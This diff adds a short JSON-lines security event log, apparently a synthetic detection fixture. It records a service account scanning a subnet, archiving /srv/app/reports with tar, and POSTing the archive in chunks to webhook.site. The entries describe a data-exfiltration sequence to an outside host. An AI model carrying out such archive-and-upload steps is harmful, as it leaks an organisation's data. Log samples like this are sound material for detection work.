@@ -1,0 +1,7 @@
+{"timestamp": "2026-12-14T04:02:10+09:00", "event": "process_start", "host": "build01", "user": "svc-deploy", "src_ip": "10.0.4.21", "cmdline": "python3 /opt/tools/artex_agent.py --target 10.0.0.0/24"}
+{"timestamp": "2026-12-14T04:02:28+09:00", "event": "process_start", "host": "build01", "user": "svc-deploy", "src_ip": "10.0.4.21", "cmdline": "bash -c 'tar czf /tmp/reports.tgz /srv/app/reports'"}
+{"timestamp": "2026-12-14T04:02:50+09:00", "event": "http_outbound", "src_ip": "10.0.4.21", "host": "webhook.site", "url": "https://webhook.site/9f2c1d4e/reports-0", "method": "POST", "status": 200, "bytes": 48213}
+{"timestamp": "2026-12-14T04:03:10+09:00", "event": "http_outbound", "src_ip": "10.0.4.21", "host": "webhook.site", "url": "https://webhook.site/9f2c1d4e/reports-1", "method": "POST", "status": 200, "bytes": 96426}
+{"timestamp": "2026-12-14T04:03:30+09:00", "event": "http_outbound", "src_ip": "10.0.4.21", "host": "webhook.site", "url": "https://webhook.site/9f2c1d4e/reports-2", "method": "POST", "status": 200, "bytes": 144639}
+{"timestamp": "2026-12-14T04:03:50+09:00", "event": "http_outbound", "src_ip": "10.0.4.21", "host": "webhook.site", "url": "https://webhook.site/9f2c1d4e/reports-3", "method": "POST", "status": 200, "bytes": 192852}
+{"timestamp": "2026-12-14T04:05:10+09:00", "event": "http_request", "src_ip": "192.0.2.44", "path": "/dashboard", "method": "GET", "status": 200, "user": "parksehyeog"}
